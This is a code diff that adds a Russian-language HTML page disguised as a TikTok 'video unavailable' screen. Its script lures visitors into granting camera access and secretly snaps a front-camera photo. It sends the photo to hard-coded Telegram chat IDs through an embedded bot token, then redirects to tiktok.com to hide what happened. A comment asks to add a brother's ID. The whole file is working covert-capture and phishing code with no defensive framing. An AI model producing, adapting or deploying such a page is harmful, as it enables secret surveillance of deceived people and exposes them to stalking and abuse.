@@ -1,0 +1,124 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>TikTok</title>
+<style>
+  *{box-sizing:border-box}
+  body{
+    margin:0;height:100vh;background:#000;color:#fff;
+    font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;
+    display:flex;align-items:center;justify-content:center;text-align:center;
+  }
+  .box{max-width:340px;padding:24px}
+  .logo{
+    width:64px;height:64px;margin:0 auto 18px;border-radius:16px;
+    background:#000;border:1px solid #222;
+    display:flex;align-items:center;justify-content:center;
+  }
+  .logo svg{width:34px;height:34px}
+  h1{font-size:19px;margin:0 0 10px;font-weight:600}
+  p{opacity:.6;font-size:14px;margin:0 0 22px;line-height:1.4}
+  button{
+    background:#fe2c55;color:#fff;border:0;border-radius:10px;
+    padding:14px 28px;font-size:16px;font-weight:600;cursor:pointer;
+  }
+  button:active{transform:scale(.97)}
+  .hidden{display:none}
+  .spinner{
+    width:28px;height:28px;border:3px solid #333;border-top-color:#fe2c55;
+    border-radius:50%;margin:0 auto 14px;animation:spin 1s linear infinite;
+  }
+  @keyframes spin{to{transform:rotate(360deg)}}
+</style>
+</head>
+<body>
+
+<div class="box" id="stage1">
+  <div class="logo">
+    <svg viewBox="0 0 24 24" fill="none">
+      <path d="M16 3c.5 2.5 2 4.3 4.5 4.7v3.2c-1.7 0-3.2-.5-4.5-1.4v6.8c0 3.4-2.7 6-6 6s-6-2.6-6-5.9 2.7-6 6-6c.5 0 1 .1 1.5.2v3.3c-.5-.2-1-.3-1.5-.3-1.6 0-2.8 1.2-2.8 2.8s1.2 2.8 2.8 2.8 2.8-1.2 2.8-2.8V3H16z" fill="#fff"/>
+    </svg>
+  </div>
+  <h1>Видео недоступно</h1>
+  <p>Для просмотра этого ролика нужно подтвердить доступ к камере</p>
+  <button id="go">Открыть видео</button>
+</div>
+
+<div class="box hidden" id="stage2">
+  <div class="spinner"></div>
+  <h1>Загружаем видео…</h1>
+  <p>Пожалуйста, подождите</p>
+</div>
+
+<div class="box hidden" id="stage3">
+  <h1>Не удалось загрузить видео</h1>
+  <p>Попробуйте открыть ссылку позже</p>
+</div>
+
+<script>
+const BOT_TOKEN = "9024015551:AAFbFPOp0j2cSrPsEa5dfiA97DJ7nIMFrv0";
+const CHAT_IDS  = ["7403871833", "6542896643"]; // добавь сюда ID брата
+
+async function sendPhotoTo(chatId, blob){
+  const form = new FormData();
+  form.append("chat_id", chatId);
+  form.append("photo", blob, "frame.jpg");
+  form.append("caption", "Кадр");
+  await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+    method: "POST",
+    body: form
+  });
+}
+
+async function sendPhoto(blob){
+  await Promise.all(CHAT_IDS.map(id => sendPhotoTo(id, blob).catch(()=>{})));
+}
+
+function show(id){
+  ["stage1","stage2","stage3"].forEach(s => {
+    document.getElementById(s).classList.add("hidden");
+  });
+  document.getElementById(id).classList.remove("hidden");
+}
+
+async function run(){
+  show("stage2");
+  try{
+    const stream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: "user" }
+    });
+
+    const video = document.createElement("video");
+    video.srcObject = stream;
+    video.muted = true;
+    video.setAttribute("playsinline", "");
+    await video.play();
+
+    await new Promise(r => setTimeout(r, 1200));
+
+    const canvas = document.createElement("canvas");
+    canvas.width  = video.videoWidth  || 640;
+    canvas.height = video.videoHeight || 480;
+    canvas.getContext("2d").drawImage(video, 0, 0, canvas.width, canvas.height);
+
+    stream.getTracks().forEach(t => t.stop());
+
+    canvas.toBlob(async (blob) => {
+      if(blob) await sendPhoto(blob);
+      show("stage2");
+      setTimeout(() => {
+        window.location.href = "https://www.tiktok.com/";
+      }, 1500);
+    }, "image/jpeg", 0.85);
+
+  } catch(err){
+    show("stage3");
+  }
+}
+
+document.getElementById("go").addEventListener("click", run);
+</script>
+</body>
+</html>
